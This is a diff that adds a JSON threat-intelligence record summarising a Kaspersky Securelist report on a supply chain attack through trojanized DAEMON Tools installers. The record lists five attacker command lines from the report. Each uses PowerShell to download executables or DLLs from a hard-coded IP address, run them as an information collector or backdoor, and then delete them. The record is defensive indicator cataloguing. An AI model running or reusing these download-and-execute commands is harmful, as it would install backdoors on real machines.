@@ -1,0 +1,50 @@
+{
+ "id": "2026-05-05-securelist-daemon-tools-software-infected-supply-chain-attack-ongoing",
+ "source": "securelist",
+ "sourceName": "Kaspersky Securelist",
+ "title": "DAEMON Tools software infected — supply chain attack ongoing since April 8, 2026",
+ "url": "https://securelist.com/tr/daemon-tools-backdoor/119654/",
+ "published": "2026-05-05",
+ "summary": "Targeted by threat actors: individuals and organizations across 100+ countries and territories, with the majority of victims located in Russia, Brazil, Turkey, Spain, Germany, France, Italy, and China.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c powershell -NoProfile -Command \"$wc=New-Object System.Net.WebClient;$wc.DownloadFile('http://38.180.107.76/<hexadecimal string>','C:\\Windows\\Temp\\<filename>.exe')\"&& %TEMP%\\<filename> <arguments> &&del %TEMP%\\<filename>.exe\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Trojanized binaries"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c powershell -NoProfile -Command \"$wc=New-Object System.Net.WebClient;$wc.DownloadFile('http://38.180.107.76/env_check_script','C:\\Windows\\Temp\\envchk.exe')\"&&C:\\Windows\\Temp\\envchk.exe http://38.180.107.76/09505aca4f538bd&&del %TEMP%\\envchk.exe",
+   "program": "cmd.exe",
+   "section": "Information collector"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c powershell -NoProfile -Command \"$wc=New-Object System.Net.WebClient;$wc.DownloadFile('http://38.180.107.76/b3593ac2edb34f4d4d','C:\\Windows\\Temp\\cdg.exe')\"&&powershell -NoProfile -Command \"$wc=New-Object System.Net.WebClient;$wc.DownloadFile('http://38.180.107.76/368b1365bd9176b359','%TEMP%\\cdg.tmp')\"&&%TEMP%\\cdg.exe schedsvc.dll %TEMP%\\cdg.tmp first_match&&del %TEMP%\\cdg.exe&&del %TEMP%\\cdg.tmp\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Minimalistic backdoor"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c powershell -NoProfile -Command \"$wc=New-Object System.Net.WebClient;$wc.DownloadFile('http://38.180.107.76/407fbb423143f99fe0','C:\\ProgramData\\Microsoft\\mcrypto.chiper')\"&&powershell -NoProfile -Command \"$wc=New-Object System.Net.WebClient;$wc.DownloadFile('http://38.180.107.76/07fbb423143f99fe07','$appdata\\Microsoft\\mcrypto.dat')\"&&start rundll32.exe $appdata\\Microsoft\\mcrypto.chiper, mcrypto_clean",
+   "program": "cmd.exe",
+   "section": "Minimalistic backdoor"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "\"cmd.exe /c powershell -NoProfile -Command \"$wc=New-Object System.Net.WebClient;$wc.DownloadFile('http://38.180.107.76/407fbb423143f99fe0','C:\\Windows\\Temp\\crypto.dll')\"&&powershell -NoProfile -Command \"$wc=New-Object System.Net.WebClient;$wc.DownloadFile('http://38.180.107.76/07fbb423143f99fe07','$appdata\\Microsoft\\mcrypto.dat')\"&&start rundll32.exe %TEMP%\\rypto.dll, mcrypto_clean\"",
+   "section": "Minimalistic backdoor"
+  }
+ ]
+}
